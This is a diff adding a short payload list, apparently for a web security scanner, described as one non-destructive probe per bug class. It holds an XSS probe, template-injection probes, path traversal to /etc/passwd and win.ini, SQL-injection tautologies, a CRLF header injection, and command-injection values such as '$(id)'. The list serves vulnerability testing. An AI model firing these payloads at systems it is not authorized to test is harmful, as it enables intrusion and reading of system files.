@@ -1,0 +1,35 @@
+#! name: quick-check
+#! description: First pass, one probe per common bug class: quotes, markup, templates, traversal, numbers, types, length, encoding. Non-destructive.
+#! tags: detect, starter
+#! keep-empty: true
+
+'
+"
+'"><svg/onload=alert(1)>
+<b>trw1</b>
+${7*7}{{7*7}}<%=7*7%>#{7*7}
+{{7*'7'}}
+../../../../etc/passwd
+..\..\..\..\windows\win.ini
+' OR '1'='1
+1 AND 1=2
+-1
+0
+99999999999999999999
+1e309
+NaN
+null
+true
+[]
+{}
+%00
+%0d%0aX-Trw: 1
+\
+;
+|id
+$(id)
+<!--
+]]>
+‮trw-rtl
+😀trw
+@@A5000@@
